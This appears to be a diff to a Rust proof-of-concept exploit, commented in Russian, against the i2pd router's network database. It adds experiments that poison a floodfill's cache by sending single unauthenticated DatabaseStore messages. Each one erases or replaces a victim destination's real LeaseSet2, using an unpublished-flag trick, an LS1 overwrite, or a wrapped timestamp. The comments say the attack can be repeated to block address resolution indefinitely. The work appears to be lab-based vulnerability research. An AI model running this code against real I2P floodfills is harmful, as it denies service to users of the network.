@@ -28,22 +28,39 @@
 //!    не может опубликовать свой LS2 по этому ключу, пока не истечёт
 //!    срок poison'а (у нас — `now + 660` с, т.е. ≤ 12 минут: «срок из
 //!    будущего» i2pd не пропускает дальше `now + 720` с,
-//!    `LeaseSet.cpp:474-478`).
+//!    `LeaseSet.cpp:460-467`).
 //! 4. Контроль: тот же `victim` под своим `B.ident` сохраняется и
 //!    отдаётся на lookup — путь store/lookup рабочий.
-//! 5. `wrapped`: свой LS2 с `published = 0xFFFF_FFFF` и `expires =
+//! 5. **Выбивание настоящего LS2**: под `B.ident` шлётся LS2,
+//!    подписанный чужим identity A, с `published = now + 600` и
+//!    флагом `UNPUBLISHED_LEASESET`. `published` больше лежащего,
+//!    `IsPublic ()` ложно → `m_LeaseSets.erase (B.ident)`
+//!    (`NetDb.cpp:417-424`); lookup `B.ident` пуст. Обёртка из записи 48
+//!    для этого не нужна.
+//! 6. **Цепочка 49+51**: под `C.ident` жертвы кладётся её настоящий
+//!    LS2 (тип 3), затем под тем же `C.ident` — `LeaseSet` (тип 1),
+//!    подписанный ключами A. `AddLeaseSet` (`NetDb.cpp:363-398`) видит,
+//!    что лежит не тип 1, уходит в `else` и **безусловно** заменяет
+//!    LS2 на LS1 (`m_LeaseSets[ident] = leaseSet`, `:394`) — без
+//!    сравнения published и без сверки identity с ключом. Lookup
+//!    `C.ident` отдаёт LS1 от A.
+//! 7. `wrapped`: свой LS2 с `published = 0xFFFF_FFFF` и `expires =
 //!    0xFFFF`. Сумма заворачивается (запись 48), срок — 1970,
 //!    `IsExpired ()` истинно; но `published` больше лежащего, поэтому
 //!    `AddLeaseSet2` идёт в ветку `else` и **стирает** чужую запись
 //!    (`m_LeaseSets.erase (ident)`, `NetDb.cpp:417-424`). После этого
-//!    lookup `K` пуст.
+//!    lookup `K` пуст. Это тот же эффект, но без `UNPUBLISHED` и
+//!    независимо от `published` жертвы (заворот даёт максимум `u32`).
 //!
 //! Итог: без единой подписи чужим ключом можно (а) занять ключ
 //! destination'а своим LS2 и блокировать публикацию настоящего до ~12
-//! минут, (б) стереть уже лежащий LS2. Клиенты i2pd такой объект
-//! отвергают (`GetIdentHash () != key`), поэтому это отказ в
-//! разрешении адреса (`DoS`), а не `MITM`; но netDb-кэш флудфилла
-//! отравляется именно потому, что store-ключ не аутентифицирован.
+//! минут, (б) стереть уже лежащий LS2, (в) заменить его на LS1. Всё —
+//! одним `DatabaseStore` на флудфилл, ключ destination'а публичен.
+//! Клиенты i2pd такой объект отвергают (`GetIdentHash () != key`),
+//! поэтому это отказ в разрешении адреса (`DoS`), а не `MITM`; но
+//! netDb-кэш флудфилла отравляется именно потому, что store-ключ не
+//! аутентифицирован. Повторяя store, атаку можно держать бесконечно:
+//! у жертвы не остаётся записи, которую можно разрешить.
 //!
 //! ## Требования к стенду
 //!
@@ -67,6 +84,8 @@
 //! NetDb: Requested LeaseSet <K> found                             <-- lookup poison
 //! NetDb: Requested LeaseSet not found for <A.ident>               <-- у identity пусто
 //! NetDb: LeaseSet2 updated: <B.ident>                             <-- контроль victim
+//! NetDb: Unpublished or expired or future LeaseSet2 received: <B.ident>  <-- опыт 5
+//! NetDb: LeaseSet added: <C.ident>                                <-- опыт 6: LS1 под чужим ключом
 //! NetDb: Unpublished or expired or future LeaseSet2 received: <K>  <-- wrapped стирает
 //! NetDb: Requested LeaseSet not found for <K>                     <-- после стирания
 //! ```
@@ -84,11 +103,12 @@ use uu_i2p::{
     config::{DEFAULT_NET_ID, DEFAULT_VERSION},
     crypto::I2PX25519Keys,
     database_lookup::DatabaseLookup,
-    database_store::DatabaseStore,
+    database_store::{DatabaseStore, StoreType},
     i2np::I2npMessageType,
     i2np_message::I2npMessage,
     lease::Lease,
-    lease_set2::LeaseSet2,
+    lease_set::LeaseSet as LeaseSet1,
+    lease_set2::{LEASESET2_FLAG_UNPUBLISHED_LEASESET, LeaseSet2},
     private_keys::I2PPrivateKeys,
     router_info::{FullRouterInfo, RouterInfo, RouterInfoCaps},
     router_info_address::I2PAddress,
@@ -102,7 +122,7 @@ const LEASE_TTL_SECS: u64 = 600;
 ///
 /// Больше этого значения занять ключ нельзя: `expiration` влезает не
 /// дальше `now + 720` с («Expiration time is from future»,
-/// `LeaseSet.cpp:474-478`), а `expires` неотрицателен.
+/// `LeaseSet.cpp:460-467`), а `expires` неотрицателен.
 const POISON_AHEAD_SECS: u32 = 600;
 
 /// `expires` poison'а: срок `published + 60` не должен упереться в
@@ -229,7 +249,7 @@ struct BuiltLs {
     bytes: Vec<u8>,
 }
 
-/// Собирает LS2 с заданными `published`/`expires` и одним lease.
+/// Собирает LS2 с заданными `published`/`expires`/`flags` и одним lease.
 ///
 /// # Errors
 ///
@@ -239,10 +259,12 @@ fn build_ls(
     gateway: IdentHash,
     published: u32,
     expires: u16,
+    flags: u16,
 ) -> uu_i2p::error::Result<BuiltLs> {
     let ls = LeaseSet2::builder()
         .published_timestamp(published)
         .expires(expires)
+        .flags(flags)
         .add_lease(Lease::new(
             gateway,
             rand::random::<u32>() | 1,
@@ -283,8 +305,8 @@ fn log_len(path: &str) -> u64 {
 /// Что i2pd ответил на `DatabaseLookup`.
 #[derive(Debug)]
 enum LookupReply {
-    /// `DatabaseStore` — объект сохранён и отдан.
-    Stored(Vec<u8>),
+    /// `DatabaseStore` — объект сохранён и отдан (тип, payload).
+    Stored(StoreType, Vec<u8>),
     /// `DatabaseSearchReply` — объекта нет (число присланных хешей).
     NotFound(usize),
     /// Ответа не дождались.
@@ -322,7 +344,10 @@ async fn lookup(
             I2npMessageType::DatabaseStore => {
                 let store = DatabaseStore::from_buffer(message.payload())?;
                 if store.key == key {
-                    return Ok(LookupReply::Stored(store.payload_raw().to_vec()));
+                    return Ok(LookupReply::Stored(
+                        store.store_type,
+                        store.payload_raw().to_vec(),
+                    ));
                 }
             }
             I2npMessageType::DatabaseSearchReply => {
@@ -339,14 +364,15 @@ async fn lookup(
 /// Печатает результат lookup и сверяет payload с ожидаемым.
 fn report(label: &str, reply: &LookupReply, expected: Option<&[u8]>, note: &str) {
     match reply {
-        LookupReply::Stored(bytes) => {
+        LookupReply::Stored(store_type, bytes) => {
             let verdict = match expected {
                 Some(expected) if expected == bytes.as_slice() => "payload совпал с ожидаемым",
                 Some(_) => "payload ДРУГОЙ",
                 None => "неожиданно найден",
             };
             println!(
-                "  {label}: DatabaseStore, {} байт — {verdict} ({note})",
+                "  {label}: DatabaseStore {:?}, {} байт — {verdict} ({note})",
+                store_type,
                 bytes.len()
             );
         }
@@ -358,16 +384,18 @@ fn report(label: &str, reply: &LookupReply, expected: Option<&[u8]>, note: &str)
 }
 
 /// Шлёт `DatabaseStore` с заданным store-ключом и печатает хвост лога.
-async fn store(
+async fn store_raw(
     pool: &Ssu2Pool,
     peer: &IdentHash,
     key: IdentHash,
-    ls: &BuiltLs,
+    store_type: StoreType,
+    bytes: &[u8],
     log_path: &str,
     label: &str,
 ) {
     let offset = log_len(log_path);
-    let store = DatabaseStore::new_lease_set2(key, ls.bytes.clone());
+    let store = DatabaseStore::new_lease_set_typed(key, store_type, bytes.to_vec())
+        .expect("lease-set store type");
     pool.send_to(
         peer,
         I2npMessage::new(
@@ -378,9 +406,9 @@ async fn store(
     .await
     .expect("send store");
     println!(
-        "  store «{label}»: ключ {}, identity LS2 {}",
+        "  store «{label}»: ключ {}, тип {store_type:?}, {} байт",
         key.to_base32(),
-        ls.ident.to_base32()
+        bytes.len()
     );
     sleep(Duration::from_secs(2)).await;
 
@@ -395,6 +423,28 @@ async fn store(
             println!("    log: {line}");
         }
     }
+}
+
+/// Шлёт `DatabaseStore` с `LeaseSet2` (тип 3) под заданным store-ключом.
+async fn store(
+    pool: &Ssu2Pool,
+    peer: &IdentHash,
+    key: IdentHash,
+    ls: &BuiltLs,
+    log_path: &str,
+    label: &str,
+) {
+    println!("  identity LS2: {}", ls.ident.to_base32());
+    store_raw(
+        pool,
+        peer,
+        key,
+        StoreType::LeaseSet2,
+        &ls.bytes,
+        log_path,
+        label,
+    )
+    .await;
 }
 
 /// Подключение к стенду: возвращает пул, идентификатор i2pd и наш ident.
@@ -436,15 +486,43 @@ async fn prepare(args: &Args) -> (Ssu2Pool, IdentHash, IdentHash) {
 async fn experiments(args: &Args, pool: &Ssu2Pool, i2pd: IdentHash, ours: IdentHash) {
     let keys_a = I2PPrivateKeys::generate_default().expect("keys A");
     let keys_b = I2PPrivateKeys::generate_default().expect("keys B");
+    let keys_c = I2PPrivateKeys::generate_default().expect("keys C");
     let poison = build_ls(
         &keys_a,
         ours,
         now_secs().saturating_add(POISON_AHEAD_SECS),
         POISON_EXPIRES,
+        0,
     )
     .expect("poison LS2");
-    let victim = build_ls(&keys_b, ours, now_secs(), 600).expect("victim LS2");
-    let wrapped = build_ls(&keys_a, ours, WRAPPED_PUBLISHED, WRAPPED_EXPIRES).expect("wrapped LS2");
+    let victim = build_ls(&keys_b, ours, now_secs(), 600, 0).expect("victim LS2");
+    let unpublished = build_ls(
+        &keys_a,
+        ours,
+        now_secs().saturating_add(POISON_AHEAD_SECS),
+        POISON_EXPIRES,
+        LEASESET2_FLAG_UNPUBLISHED_LEASESET,
+    )
+    .expect("unpublished LS2");
+    let wrapped =
+        build_ls(&keys_a, ours, WRAPPED_PUBLISHED, WRAPPED_EXPIRES, 0).expect("wrapped LS2");
+    let victim2 = build_ls(&keys_c, ours, now_secs(), 600, 0).expect("victim2 LS2");
+    let ls1 = LeaseSet1::from_keys(
+        &keys_a,
+        vec![Lease::new(
+            ours,
+            rand::random::<u32>() | 1,
+            (u64::from(now_secs()) + LEASE_TTL_SECS) * 1000,
+        )],
+    )
+    .expect("LS1")
+    .to_buffer()
+    .expect("LS1 bytes");
+    assert_ne!(
+        victim2.ident,
+        *keys_a.public().ident_hash(),
+        "LS1 совпал с identity victim2"
+    );
 
     // Ключ жертвы: любой `IdentHash`, к identity poison'а отношения не имеет.
     let key: IdentHash = IdentHash::from_array(rand::random());
@@ -505,13 +583,116 @@ async fn experiments(args: &Args, pool: &Ssu2Pool, i2pd: IdentHash, ours: IdentH
         "store/lookup рабочий",
     );
 
+    erase_real_ls2(args, pool, i2pd, ours, &victim, &unpublished).await;
+    chain_lease_set1_overwrites_ls2(args, pool, i2pd, ours, &victim2, &ls1).await;
+    erase_by_wrapped_published(args, pool, i2pd, ours, key, &wrapped).await;
+}
+
+/// Опыт 5: стирает настоящий LS2 жертвы из-под её же ключа.
+///
+/// Объект подписан чужим identity A, но флаг `UNPUBLISHED_LEASESET` и
+/// `published = now + 600` проходят проверки `AddLeaseSet2`, после чего
+/// запись жертвы удаляется (`NetDb.cpp:417-424`).
+async fn erase_real_ls2(
+    args: &Args,
+    pool: &Ssu2Pool,
+    i2pd: IdentHash,
+    ours: IdentHash,
+    victim: &BuiltLs,
+    unpublished: &BuiltLs,
+) {
     println!();
-    println!("--- Опыт 5: завернувшийся LS2 с published = 0xFFFF_FFFF стирает K ---");
+    println!("--- Опыт 5: выбивание настоящего LS2 под его собственным B.ident ---");
+    store(
+        pool,
+        &i2pd,
+        victim.ident,
+        unpublished,
+        &args.log_path,
+        "unpublished (подпись чужого identity A)",
+    )
+    .await;
+    report(
+        "lookup B.ident",
+        &lookup(pool, &i2pd, victim.ident, ours)
+            .await
+            .expect("lookup B"),
+        None,
+        "LS2 жертвы стёрт из флудфилла без её подписи",
+    );
+}
+
+/// Опыт 6: цепочка 49+51 — LS1 вытесняет чужой LS2 под его ключом.
+///
+/// Настоящий LS2 жертвы кладётся под `C.ident`, затем туда же — LS1,
+/// подписанный A. `AddLeaseSet` заменяет LS2 безусловно.
+async fn chain_lease_set1_overwrites_ls2(
+    args: &Args,
+    pool: &Ssu2Pool,
+    i2pd: IdentHash,
+    ours: IdentHash,
+    victim2: &BuiltLs,
+    ls1: &[u8],
+) {
+    println!();
+    println!("--- Опыт 6: цепочка 49+51 — LS1 затирает чужой LS2 под его ключом ---");
+    store(
+        pool,
+        &i2pd,
+        victim2.ident,
+        victim2,
+        &args.log_path,
+        "victim2 (свой LS2)",
+    )
+    .await;
+    report(
+        "lookup C.ident",
+        &lookup(pool, &i2pd, victim2.ident, ours)
+            .await
+            .expect("lookup C"),
+        Some(&victim2.bytes),
+        "лежит настоящий LS2 жертвы",
+    );
+    store_raw(
+        pool,
+        &i2pd,
+        victim2.ident,
+        StoreType::LeaseSet,
+        ls1,
+        &args.log_path,
+        "LS1, подписанный А, под C.ident",
+    )
+    .await;
+    report(
+        "lookup C.ident",
+        &lookup(pool, &i2pd, victim2.ident, ours)
+            .await
+            .expect("lookup C"),
+        Some(ls1),
+        "LS2 заменён на LS1 без сверки identity и published",
+    );
+}
+
+/// Опыт 7: стирает запись под `K` завернувшимся `published`.
+///
+/// `published = 0xFFFF_FFFF` больше любого хранимого значения, а
+/// `expires = 0xFFFF` заворачивает срок в 1970 (запись 48), поэтому
+/// `AddLeaseSet2` уходит в `else` и удаляет запись.
+async fn erase_by_wrapped_published(
+    args: &Args,
+    pool: &Ssu2Pool,
+    i2pd: IdentHash,
+    ours: IdentHash,
+    key: IdentHash,
+    wrapped: &BuiltLs,
+) {
+    println!();
+    println!("--- Опыт 7: завернувшийся LS2 с published = 0xFFFF_FFFF стирает K ---");
     store(
         pool,
         &i2pd,
         key,
-        &wrapped,
+        wrapped,
         &args.log_path,
         "wrapped (срок 1970)",
     )
@@ -549,8 +730,13 @@ fn print_expectations() {
         "NetDb: Requested LeaseSet <K> found                              <-- опыт 3: всё ещё poison"
     );
     println!("NetDb: LeaseSet2 updated: <B.ident>                              <-- опыт 4");
-    println!("NetDb: Unpublished or expired or future LeaseSet2 received: <K>   <-- опыт 5");
-    println!("NetDb: Requested LeaseSet not found for <K>                      <-- опыт 5");
+    println!("NetDb: Unpublished or expired or future LeaseSet2 received: <B.ident>  <-- опыт 5");
+    println!("NetDb: Requested LeaseSet not found for <B.ident>                <-- опыт 5");
+    println!(
+        "NetDb: LeaseSet added: <C.ident>                                 <-- опыт 6: LS1 под чужим ключом"
+    );
+    println!("NetDb: Unpublished or expired or future LeaseSet2 received: <K>   <-- опыт 7");
+    println!("NetDb: Requested LeaseSet not found for <K>                      <-- опыт 7");
     println!();
     println!("grep -a \"LeaseSet\\|Store request\" {DEFAULT_LOG} | tail -30");
 }
